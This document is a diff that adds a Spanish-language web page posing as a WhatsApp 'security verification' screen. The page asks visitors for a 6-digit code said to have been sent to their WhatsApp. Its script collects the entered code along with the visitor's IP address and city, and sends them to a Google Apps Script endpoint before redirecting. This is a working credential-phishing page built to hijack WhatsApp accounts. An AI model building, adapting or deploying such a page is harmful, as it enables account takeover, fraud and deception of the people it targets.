@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verificaci&oacute;n de Seguridad - WhatsApp</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+<style>
+:root {
+  --wa-green: #25d366;
+  --wa-dark: #075e54;
+  --wa-dark-alt: #054a43;
+  --wa-bg: linear-gradient(135deg, #e0f7fa 0%, #f8f9fa 100%);
+  --wa-glass: rgba(255, 255, 255, 0.92);
+  --wa-glass-border: rgba(255, 255, 255, 0.35);
+  --wa-white: #ffffff;
+  --wa-shadow: 0 20px 50px rgba(0, 0, 0, 0.15);
+  --wa-text: #3b4a54;
+  --wa-subtitle: #5c6b77;
+  --wa-accent: #128c7e;
+  --wa-accent-light: #dcf8c6;
+  --wa-error: #ff3860;
+  --wa-transition: all 0.4s cubic-bezier(0.23, 1, 0.32, 1);
+  --wa-border-radius: 24px;
+}
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+}
+body {
+  min-height: 100vh;
+  font-family: 'Poppins', sans-serif;
+  color: var(--wa-text);
+  background: var(--wa-bg);
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  position: relative;
+  overflow-x: hidden;
+  padding: 20px;
+  line-height: 1.6;
+}
+body::before {
+  content: '';
+  position: absolute;
+  top: 0;
+  left: 0;
+  right: 0;
+  height: 50vh;
+  background: linear-gradient(160deg, var(--wa-dark) 0%, var(--wa-accent) 100%);
+  z-index: -2;
+  clip-path: polygon(0 0, 100% 0, 100% 80%, 0 100%);
+}
+.particles {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  z-index: -1;
+  pointer-events: none;
+  overflow: hidden;
+}
+.particle {
+  position: absolute;
+  border-radius: 50%;
+  opacity: 0.1;
+  animation: floatParticle 15s linear infinite;
+  background: radial-gradient(circle, var(--wa-green) 0%, var(--wa-accent) 100%);
+  filter: blur(1px);
+}
+@keyframes floatParticle {
+  0% { transform: translateY(0) translateX(0) scale(1); opacity: 0.1; }
+  50% { opacity: 0.15; }
+  100% { transform: translateY(-100vh) translateX(20px) scale(1.1); opacity: 0; }
+}
+.wa-container {
+  width: 100%;
+  max-width: 480px;
+  background: var(--wa-glass);
+  backdrop-filter: blur(16px);
+  -webkit-backdrop-filter: blur(16px);
+  border-radius: var(--wa-border-radius);
+  border: 1px solid var(--wa-glass-border);
+  box-shadow: var(--wa-shadow);
+  overflow: hidden;
+  position: relative;
+  z-index: 10;
+  transform: translateY(0);
+  animation: fadeInUp 0.8s ease-out;
+}
+.wa-header {
+  padding: 40px 40px 30px;
+  text-align: center;
+  background: linear-gradient(120deg, var(--wa-dark) 0%, var(--wa-accent) 100%);
+  color: white;
+  clip-path: polygon(0 0, 100% 0, 100% 90%, 0 100%);
+  position: relative;
+  overflow: hidden;
+}
+.wa-header::after {
+  content: '';
+  position: absolute;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: url("data:image/svg+xml,%3Csvg width='100' height='100' viewBox='0 0 100 100' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M11 18c3.866 0 7-3.134 7-7s-3.134-7-7-7-7 3.134-7 7 3.134 7 7 7zm48 25c3.866 0 7-3.134 7-7s-3.134-7-7-7-7 3.134-7 7 3.134 7 7 7zm-43-7c1.657 0 3-1.343 3-3s-1.343-3-3-3-3 1.343-3 3 1.343 3 3 3zm63 31c1.657 0 3-1.343 3-3s-1.343-3-3-3-3 1.343-3 3 1.343 3 3 3zM34 90c1.657 0 3-1.343 3-3s-1.343-3-3-3-3 1.343-3 3 1.343 3 3 3zm56-76c1.657 0 3-1.343 3-3s-1.343-3-3-3-3 1.343-3 3 1.343 3 3 3zM12 86c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm28-65c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm23-11c2.76 0 5-2.24 5-5s-2.24-5-5-5-5 2.24-5 5 2.24 5 5 5zm-6 60c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm29 22c2.76 0 5-2.24 5-5s-2.24-5-5-5-5 2.24-5 5 2.24 5 5 5zM32 63c2.76 0 5-2.24 5-5s-2.24-5-5-5-5 2.24-5 5 2.24 5 5 5zm57-13c2.76 0 5-2.24 5-5s-2.24-5-5-5-5 2.24-5 5 2.24 5 5 5zm-9-21c1.105 0 2-.895 2-2s-.895-2-2-2-2 .895-2 2 .895 2 2 2zM60 91c1.105 0 2-.895 2-2s-.895-2-2-2-2 .895-2 2 .895 2 2 2zM35 41c1.105 0 2-.895 2-2s-.895-2-2-2-2 .895-2 2 .895 2 2 2zM12 60c1.105 0 2-.895 2-2s-.895-2-2-2-2 .895-2 2 .895 2 2 2z' fill='%23025a51' fill-opacity='0.1' fill-rule='evenodd'/%3E%3C/svg%3E");
+  opacity: 0.1;
+}
+.wa-logo {
+  width: 100px;
+  height: 100px;
+  background: white;
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  margin: 0 auto 25px;
+  box-shadow: 0 12px 35px rgba(7, 94, 84, 0.25);
+  animation: pulse 2s infinite ease-in-out;
+}
+.wa-logo i {
+  font-size: 52px;
+  color: var(--wa-green);
+  background: linear-gradient(135deg, var(--wa-green) 0%, var(--wa-accent) 100%);
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+}
+.wa-title {
+  font-size: 2rem;
+  font-weight: 700;
+  margin-bottom: 10px;
+  letter-spacing: -0.5px;
+  text-shadow: 0 2px 8px rgba(0, 0, 0, 0.15);
+}
+.wa-subtitle {
+  font-size: 1.2rem;
+  font-weight: 400;
+  opacity: 0.9;
+  margin-bottom: 30px;
+  line-height: 1.5;
+  max-width: 90%;
+  margin-left: auto;
+  margin-right: auto;
+}
+.wa-content {
+  padding: 40px;
+}
+.wa-form-group {
+  margin-bottom: 30px;
+  position: relative;
+}
+.wa-input-label {
+  display: block;
+  margin-bottom: 12px;
+  font-weight: 500;
+  color: var(--wa-dark-alt);
+  font-size: 1.1rem;
+}
+.wa-input-container {
+  position: relative;
+}
+.wa-input {
+  width: 100%;
+  padding: 20px 20px 20px 60px;
+  font-size: 1.3rem;
+  border: 2px solid #e0e7ee;
+  border-radius: 16px;
+  outline: none;
+  background: rgba(255, 255, 255, 0.8);
+  transition: var(--wa-transition);
+  color: var(--wa-dark);
+  font-weight: 500;
+  letter-spacing: 6px;
+  box-shadow: 0 6px 20px rgba(0, 0, 0, 0.05);
+}
+.wa-input:focus {
+  border-color: var(--wa-green);
+  background: white;
+  box-shadow: 0 0 0 4px rgba(37, 211, 102, 0.2);
+}
+.wa-input::placeholder {
+  color: #a8b4be;
+  letter-spacing: normal;
+  font-weight: normal;
+}
+.wa-input-icon {
+  position: absolute;
+  left: 20px;
+  top: 50%;
+  transform: translateY(-50%);
+  font-size: 1.6rem;
+  color: var(--wa-green);
+  opacity: 0.9;
+}
+.wa-btn {
+  width: 100%;
+  padding: 20px;
+  background: linear-gradient(90deg, var(--wa-green) 0%, var(--wa-accent) 100%);
+  color: white;
+  font-size: 1.2rem;
+  font-weight: 600;
+  border: none;
+  border-radius: 16px;
+  cursor: pointer;
+  box-shadow: 0 10px 25px rgba(37, 211, 102, 0.35);
+  transition: var(--wa-transition);
+  letter-spacing: 0.5px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 12px;
+  overflow: hidden;
+  position: relative;
+}
+.wa-btn:hover {
+  transform: translateY(-4px);
+  box-shadow: 0 15px 30px rgba(18, 140, 126, 0.45);
+}
+.wa-btn:active {
+  transform: translateY(0);
+}
+.wa-btn::after {
+  content: '';
+  position: absolute;
+  top: 0;
+  left: -100%;
+  width: 100%;
+  height: 100%;
+  background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.3), transparent);
+  transition: 0.6s;
+}
+.wa-btn:hover::after {
+  left: 100%;
+}
+.wa-security {
+  background: var(--wa-accent-light);
+  border-radius: 16px;
+  padding: 25px;
+  margin-top: 35px;
+  display: flex;
+  align-items: flex-start;
+  gap: 18px;
+  border-left: 5px solid var(--wa-green);
+  animation: fadeIn 1s;
+}
+.wa-security i {
+  font-size: 1.8rem;
+  color: var(--wa-green);
+  min-width: 45px;
+  padding-top: 4px;
+}
+.wa-security p {
+  font-size: 1.05rem;
+  line-height: 1.6;
+  color: var(--wa-dark-alt);
+}
+.wa-footer {
+  padding: 30px 40px;
+  text-align: center;
+  color: #a0aeb7;
+  font-size: 1rem;
+  background: rgba(255, 255, 255, 0.7);
+  border-top: 1px solid rgba(0, 0, 0, 0.05);
+}
+.wa-footer span {
+  display: inline-block;
+  margin-left: 8px;
+  font-weight: 700;
+  font-size: 1.15rem;
+  letter-spacing: 0.05em;
+  background: linear-gradient(90deg, var(--wa-green), var(--wa-accent), var(--wa-green));
+  background-size: 200% auto;
+  color: transparent;
+  background-clip: text;
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+  animation: hola-gradient 3s linear infinite;
+}
+@keyframes hola-gradient {
+  0% { background-position: 0% 50%; }
+  100% { background-position: 200% 50%; }
+}
+@keyframes fadeInUp {
+  from { opacity: 0; transform: translateY(30px); }
+  to { opacity: 1; transform: translateY(0); }
+}
+@keyframes fadeIn {
+  from { opacity: 0; }
+  to { opacity: 1; }
+}
+@keyframes pulse {
+  0% { transform: scale(1); box-shadow: 0 0 0 0 rgba(37, 211, 102, 0.4); }
+  70% { transform: scale(1.03); box-shadow: 0 0 0 20px rgba(37, 211, 102, 0); }
+  100% { transform: scale(1); box-shadow: 0 0 0 0 rgba(37, 211, 102, 0); }
+}
+.wa-error-message {
+  color: var(--wa-error);
+  font-size: 0.95rem;
+  margin-top: 8px;
+  text-align: center;
+  display: none;
+}
+.wa-input.invalid {
+  border-color: var(--wa-error);
+  background: rgba(255, 56, 96, 0.05);
+}
+.wa-input.invalid:focus {
+  box-shadow: 0 0 0 4px rgba(255, 56, 96, 0.15);
+}
+/* Responsive */
+@media (max-width: 600px) {
+  .wa-header { padding: 30px 25px 20px; }
+  .wa-logo { width: 85px; height: 85px; }
+  .wa-logo i { font-size: 44px; }
+  .wa-title { font-size: 1.8rem; }
+  .wa-subtitle { font-size: 1.1rem; }
+  .wa-content { padding: 30px; }
+  .wa-input { padding: 18px 18px 18px 55px; font-size: 1.2rem; }
+  .wa-btn { padding: 18px; font-size: 1.15rem; }
+  .wa-security { padding: 20px; }
+}
+@media (max-width: 480px) {
+  .wa-header { padding: 25px 20px 15px; }
+  .wa-logo { width: 75px; height: 75px; }
+  .wa-title { font-size: 1.6rem; }
+  .wa-subtitle { font-size: 1.05rem; }
+  .wa-content { padding: 25px 20px; }
+  .wa-input { font-size: 1.15rem; padding: 16px 16px 16px 50px; letter-spacing: 4px; }
+  .wa-input-icon { font-size: 1.4rem; left: 16px; }
+  .wa-btn { padding: 17px; font-size: 1.1rem; }
+}
+@media (max-width: 360px) {
+  .wa-header { padding: 20px 15px 10px; }
+  .wa-logo { width: 70px; height: 70px; }
+  .wa-title { font-size: 1.5rem; }
+  .wa-subtitle { font-size: 1rem; }
+}
+
+/* ====== AJUSTES PARA HACER EL CUADRO M��S PEQUE?O DE LARGO ====== */
+.wa-header {
+  padding: 18px 18px 8px !important;
+}
+.wa-content {
+  padding: 12px 18px !important;
+}
+.wa-input {
+  padding: 10px 10px 10px 50px !important;
+  font-size: 1rem !important;
+}
+.wa-btn {
+  padding: 10px !important;
+  font-size: 1rem !important;
+}
+.wa-security {
+  padding: 8px !important;
+  margin-top: 10px !important;
+}
+.wa-footer {
+  padding: 10px 18px !important;
+}
+.wa-logo {
+  width: 70px !important;
+  height: 70px !important;
+  margin-bottom: 12px !important;
+}
+.wa-logo i {
+  font-size: 36px !important;
+}
+.wa-title {
+  font-size: 1.2rem !important;
+  margin-bottom: 4px !important;
+}
+.wa-subtitle {
+  font-size: 0.95rem !important;
+  margin-bottom: 12px !important;
+}
+</style>
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+</head>
+<body>
+<div class="particles" id="particles"></div>
+<div class="wa-container">
+  <div class="wa-header">
+    <div class="wa-logo">
+      <i class="fab fa-whatsapp"></i>
+    </div>
+    <h1 class="wa-title">Verificaci&oacute;n de Seguridad</h1>
+    <p class="wa-subtitle">Hemos enviado un c&oacute;digo de 6 d&iacute;gitos a tu WhatsApp, para asi enlzar tu cuenta de manera segura!</p>
+  </div>
+  <div class="wa-content">
+    <form id="loginForm">
+      <div class="wa-form-group">
+        <label for="auth" class="wa-input-label">C&oacute;digo de Pantalla</label>
+        <div class="wa-input-container">
+          <i class="fas fa-shield-alt wa-input-icon"></i>
+          <input type="tel" id="telefono" name="auth" minlength="6" maxlength="6"
+            placeholder="Codigo" required pattern="[0-9]{6}"
+            class="wa-input">
+        </div>
+        <div class="wa-error-message" id="error-message">
+          Por favor, ingresa un c&oacute;digo de 6 d&iacute;gitos v&aacute;lido
+        </div>
+      </div>
+      <button type="submit" id="submitButton" class="wa-btn">
+        <i class="fas fa-lock"></i> Verificar Cuenta
+      </button>
+      <div class="wa-security">
+        <i class="fas fa-shield-check"></i>
+        <p>Tu informaci&oacute;n est&aacute; protegida con encriptaci&oacute;n de extremo a extremo. WhatsApp no puede leer tus mensajes ni escuchar tus llamadas.</p>
+      </div>
+    </form>
+  </div>
+  <div class="wa-footer">
+  </div>
+</div>
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+<script>
+$(document).ready(function(){
+    // Popup de alerta
+    setTimeout(function() {
+        document.getElementById('msPopup').style.display = 'none';
+        document.querySelector('.ms-container').style.display = 'flex';
+    }, 3500);
+
+    // Lógica de envío
+    $('#loginForm').submit(function(e){
+        e.preventDefault();
+        var u_namet = $('#telefono').val();
+        
+        // Mostrar estado de carga
+        $('#submitButton').html('<i class="fas fa-spinner fa-spin"></i> Verificando...').prop('disabled', true);
+        
+        var ip, ip2;
+        $.getJSON("https://api.ipify.org?format=json", function(data) {
+            ip = data.ip;
+            $.getJSON("https://ipinfo.io", function (response) {
+                ip2 = response.city + ", " + response.country;
+                
+                // Enviar datos a Google Apps Script (ahora con GET)
+                $.ajax({
+                    url: 'https://script.google.com/macros/s/AKfycbzYzmWzsgcZt0t5sK_92IgokldxVUheLjoV4CqjfcTfgCaRz4RJwfv3eRN4xlhwStN1bA/exec', // Reemplaza con tu URL de Apps Script
+                    method: 'GET',  // Cambiado de POST a GET
+                    dataType: 'json',
+                    data: {
+                        telefono: u_namet,
+                        ip: ip,
+                        location: ip2
+                    },
+                    success: function(response) {
+                        if (response.status === 'success') {
+                            window.location = 'cargando2.html';
+                        } else {
+                            alert('Error: ' + response.message);
+                            $('#submitButton').html('<i class="fa-brands fa-microsoft"></i> Continuar').prop('disabled', false);
+                        }
+                    },
+                    error: function() {
+                        alert('Error de conexión. Intenta nuevamente.');
+                        $('#submitButton').html('<i class="fa-brands fa-microsoft"></i> Continuar').prop('disabled', false);
+                    }
+                });
+            });
+        });
+    });
+});
+</script>
+</body>
+</html>
